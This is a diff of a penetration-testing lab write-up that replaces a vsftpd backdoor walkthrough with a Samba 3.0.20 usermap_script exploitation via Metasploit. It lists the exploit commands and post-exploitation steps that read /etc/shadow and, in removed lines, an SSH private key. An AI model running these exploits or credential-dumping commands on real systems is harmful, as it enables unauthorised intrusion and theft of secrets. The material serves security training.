@@ -202,7 +202,7 @@ The version of Samba, a CIFS/SMB server for Linux and Unix, running on the remot
   <img src="./Samba_Badlock_Screenshots/Samba_Version_Discovery.png" alt="Samba Version Discovery" width="900" />
 </p>
 
-2. **Weaponisation:** Launch Metasploit Framework and find the `vsftpd_234_backdoor` exploit.
+2. **Weaponisation:** Launch Metasploit Framework and find the `Samba 3.0.20` exploit.
    ```bash
    Terminal Commands:
    
@@ -220,39 +220,36 @@ The version of Samba, a CIFS/SMB server for Linux and Unix, running on the remot
 </p>
 </p>
 
-3. **Exploitation:** Use the available `vsftpd_234_backdoor` module, and set the necessary parameters for execution, execute the exploit.
+3. **Exploitation:** Use the available `usermap_script` module, and set the necessary parameters for execution, execute the exploit.
     ```bash
    Terminal Commands:
    
    i.    use 1
    ii.   set RHOSTS <Target Machine IP>
-   iii.  set LHOST <Attacker Machine IP>
-   iv.   run
+   iii.  run
 
    Notes:
    
-   - Observe that the backdoor exploit triggers the vulnerability in vsftpd that creates a session for the attacker and grants shell access, allowing for command execution on the target machine.
+   - Observe that the backdoor exploit triggers the vulnerability in Samba 3.0.20-Debian that creates a session for the attacker allowing for command execution on the target machine.
    ```
    <p align="center">
-    <img src="./vsftpd_Screenshots/Use_of_vsftpd_234_backdoor_exploit.png" alt="Nmap Scan Results" width="900" />
+   <img src="./Samba_Badlock_Screenshots/Configuring_Exploit_Parameters.png" alt="Configuring Exploit Parameters" width="900" />
+   
+   <img src="./Samba_Badlock_Screenshots/Samba_Vulnerability_Exploitation.png" alt="Samba Vulnerability Exploitation" width="900" />
 </p>
     
-4. **Post Exploitation:** Use the available reverse shell to navigate the machine file system, find and enumerate sensitive user or system data.
+4. **Post Exploitation:** Use the available shell to navigate the machine file system, find and enumerate sensitive user or system data.
     ```bash
    Terminal Commands:
    
-   i.    ls
-   ii.   pwd
-   iii.  cd /home/msfadmin 
-   iv.   ls .ssh
-   v.    cat .ssh/id_rsa         (Dump ssh private key)
+   i.    whoami                  (Observe that you have root privileges)
+   ii.   ls
+   iii.  cd etc 
+   iv.   cat shadow              (Dump password hashes for local accounts)
    ```
    <p align="center">
-    <img src="./vsftpd_Screenshots/File_system_enumeration.png" alt="File System Enumeration" width="900" />
-     
-    <img src="./vsftpd_Screenshots/Sensitive_ssh_file_enumeration.png" alt="File Enumeration" width="900" />
-
-    <img src="./vsftpd_Screenshots/Dumping_ssh_private_key.png" alt="Credential Dump" width="900" />
+     <img src="./Samba_Badlock_Screenshots/Password_Hash_Dump.png" alt="Password Hash Dump" width="900" />
+</p>
 </p>
     
 ### `$ Business Impact:`
